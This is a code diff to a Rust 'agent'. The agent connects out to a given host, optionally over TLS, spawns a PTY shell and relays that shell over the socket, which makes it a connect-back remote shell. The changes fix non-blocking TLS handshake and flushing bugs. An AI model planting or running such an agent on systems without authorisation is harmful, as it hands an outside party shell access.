@@ -452,11 +452,16 @@ impl TlsClient {
     }
 
     fn write(&mut self, buf: &[u8]) -> std::io::Result<usize> {
+        // P2: once rustls accepted the plaintext, report it as written even
+        // if flushing records hits WouldBlock - pending records live in the
+        // connection and are flushed by flush_all()/the next write. Returning
+        // Err here would make the caller resend the same bytes.
         let n = self.conn.writer().write(buf).unwrap_or(0);
         while self.conn.wants_write() {
             match self.conn.write_tls(&mut self.sock) {
                 Ok(0) => break,
                 Ok(_) => {}
+                Err(e) if e.kind() == std::io::ErrorKind::WouldBlock => break,
                 Err(e) => return Err(e),
             }
         }
@@ -471,6 +476,17 @@ enum Sock {
 }
 
 impl Sock {
+    fn set_nonblocking(&mut self) {
+        match self {
+            Sock::Plain(s) => {
+                let _ = s.set_nonblocking(true);
+            }
+            Sock::Tls(t) => {
+                let _ = t.sock.set_nonblocking(true);
+            }
+        }
+    }
+
     fn read(&mut self, buf: &mut [u8]) -> std::io::Result<usize> {
         match self {
             Sock::Plain(s) => s.read(buf),
@@ -516,9 +532,10 @@ impl Sock {
 fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8], tls: bool) -> Result<(), String> {
     let stream = TcpStream::connect((host, port)).map_err(|e| e.to_string())?;
     stream.set_nodelay(true).ok();
-    // Non-blocking: the poll loop drives all I/O; blocking reads would
-    // stall the whole agent on a split TLS record.
-    let _ = stream.set_nonblocking(true);
+    // P1: TLS handshake and banner run BLOCKING (read_tls with a
+    // non-blocking socket would fail instantly on WouldBlock before the
+    // server answers). Non-blocking is enabled only afterwards, once the
+    // poll loop drives all I/O.
     let mut sock: Sock = if tls {
         let client = TlsClient::connect(stream)?;
         Sock::Tls(Box::new(client))
@@ -543,6 +560,11 @@ fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8], tls: bool) -> Resu
             Err(e) => return Err(format!("banner send failed: {e}")),
         }
     }
+    if let Err(e) = sock.flush_all() {
+        return Err(format!("banner flush failed: {e}"));
+    }
+    // Switch to the non-blocking poll-driven mode ONLY now.
+    sock.set_nonblocking();
 
     // PTY master + child shell.
     let shell = std::env::var("SHELL").unwrap_or_else(|_| "/bin/sh".to_string());
@@ -623,15 +645,20 @@ fn run(host: &str, port: u16, key: Option<&str>, salt: &[u8], tls: bool) -> Resu
     let mut proc_streams: Vec<([u8; 2], [u8; 2], [u8; 2])> = Vec::new();
 
     loop {
-        // Drain pending socket writes first.
+        // Drain pending socket writes first; also flush pending TLS records
+        // even when out is empty (P2) so rustls never stalls behind them.
         if !out.is_empty() {
             match sock.write(&out) {
                 Ok(n) => {
                     out.drain(..n);
-                    let _ = sock.flush_all();
                 }
                 Err(ref e) if e.kind() == std::io::ErrorKind::WouldBlock => {}
                 Err(_) => return Err("socket write failed".to_string()),
+            }
+        }
+        if let Err(e) = sock.flush_all() {
+            if e.kind() != std::io::ErrorKind::WouldBlock {
+                return Err(format!("socket flush failed: {e}"));
             }
         }
         let sock_fd = sock.raw_fd();
